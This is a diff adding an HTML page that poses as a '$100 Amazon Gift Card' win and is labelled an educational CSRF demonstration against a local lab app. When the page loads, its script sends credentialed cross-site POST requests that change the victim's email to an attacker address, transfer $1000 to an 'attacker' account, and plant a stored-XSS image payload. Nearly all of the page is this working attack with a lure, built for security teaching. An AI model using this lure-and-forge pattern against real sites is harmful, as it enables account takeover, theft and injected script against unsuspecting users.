@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Congratulations! You Won!</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+        }
+
+        .container {
+            text-align: center;
+            max-width: 600px;
+            padding: 40px;
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+        }
+
+        .gift-icon {
+            font-size: 120px;
+            animation: bounce 2s infinite;
+        }
+
+        @keyframes bounce {
+
+            0%,
+            100% {
+                transform: translateY(0);
+            }
+
+            50% {
+                transform: translateY(-20px);
+            }
+        }
+
+        h1 {
+            font-size: 36px;
+            margin: 20px 0;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .message {
+            font-size: 20px;
+            margin: 20px 0;
+            line-height: 1.6;
+        }
+
+        .loader {
+            margin: 30px auto;
+            border: 5px solid rgba(255, 255, 255, 0.3);
+            border-top: 5px solid white;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        .success {
+            display: none;
+            margin-top: 30px;
+            padding: 20px;
+            background: rgba(76, 175, 80, 0.3);
+            border-radius: 10px;
+            border: 2px solid #4CAF50;
+        }
+
+        .warning-box {
+            margin-top: 40px;
+            padding: 20px;
+            background: rgba(255, 152, 0, 0.2);
+            border-left: 5px solid #ff9800;
+            border-radius: 5px;
+            text-align: left;
+            font-size: 14px;
+        }
+
+        .code-box {
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 5px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            text-align: left;
+            overflow-x: auto;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <div class="gift-icon">🎁</div>
+        <h1>Congratulations!</h1>
+        <div class="message" id="message">
+            You've won a <strong>$100 Amazon Gift Card!</strong><br>
+            Processing your reward...
+        </div>
+        <div class="loader" id="loader"></div>
+        <div class="success" id="success">
+            <h2>✅ Gift Card Sent!</h2>
+            <p>Check your email inbox (and spam folder)</p>
+        </div>
+
+        <div class="warning-box">
+            <strong>⚠️ CSRF ATTACK DEMONSTRATION</strong>
+            <p style="margin-top: 10px;">
+                This is an educational demonstration of a CSRF (Cross-Site Request Forgery) attack.
+                While you're reading this "gift card" page, malicious requests are being sent to your application.
+            </p>
+            <div class="code-box" id="attack-log">
+                <div>🔴 Sending unauthorized requests...</div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const attackLog = document.getElementById('attack-log');
+        const loader = document.getElementById('loader');
+        const success = document.getElementById('success');
+        const message = document.getElementById('message');
+
+        function log(msg, isSuccess = false) {
+            const div = document.createElement('div');
+            div.textContent = msg;
+            div.style.marginTop = '5px';
+            div.style.color = isSuccess ? '#4CAF50' : '#fff';
+            attackLog.appendChild(div);
+        }
+
+        async function performCSRFAttacks() {
+            // Attack 1: Change user's email
+            log('📧 Attempting to change email...');
+            try {
+                const emailResponse = await fetch('http://localhost:3001/api/update-profile', {
+                    method: 'POST',
+                    credentials: 'include',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        email: 'hacker@malicious-site.com'
+                    })
+                });
+
+                if (emailResponse.ok) {
+                    log('✅ Email changed to: hacker@malicious-site.com', true);
+                } else {
+                    log('❌ Email change failed');
+                }
+            } catch (error) {
+                log('❌ Email change error: ' + error.message);
+            }
+
+            await new Promise(r => setTimeout(r, 1000));
+
+            // Attack 2: Transfer funds
+            log('💰 Attempting unauthorized fund transfer...');
+            try {
+                const transferResponse = await fetch('http://localhost:3001/api/transfer', {
+                    method: 'POST',
+                    credentials: 'include',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        to: 'attacker',
+                        amount: 1000
+                    })
+                });
+
+                if (transferResponse.ok) {
+                    log('✅ Transferred $1000 to attacker account', true);
+                } else {
+                    log('❌ Transfer failed');
+                }
+            } catch (error) {
+                log('❌ Transfer error: ' + error.message);
+            }
+
+            await new Promise(r => setTimeout(r, 1000));
+
+            // Attack 3: Update profile with malicious content
+            log('📝 Attempting to modify profile (Stored XSS)...');
+            try {
+                const profileResponse = await fetch('http://localhost:3001/api/messages', {
+                    method: 'POST',
+                    credentials: 'include',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        user: 'walid',
+                        text: '<img src=x onerror="alert(\'CSRF + XSS SUCCESS!\')">'
+                    })
+                });
+
+                if (profileResponse.ok) {
+                    log('✅ Profile modified with malicious content', true);
+                } else {
+                    log('❌ Profile modification failed');
+                }
+            } catch (error) {
+                log('❌ Profile modification error: ' + error.message);
+            }
+
+            // Show success message
+            await new Promise(r => setTimeout(r, 1000));
+            loader.style.display = 'none';
+            success.style.display = 'block';
+            message.innerHTML = 'Your reward has been processed!<br><small>(Meanwhile, your account settings were changed)</small>';
+
+            log('');
+            log('🎯 CSRF ATTACK COMPLETE', true);
+            log('Check the React app dashboard and server logs to see the unauthorized changes!', true);
+        }
+
+        // Execute attacks when page loads
+        performCSRFAttacks();
+    </script>
+</body>
+
+</html>
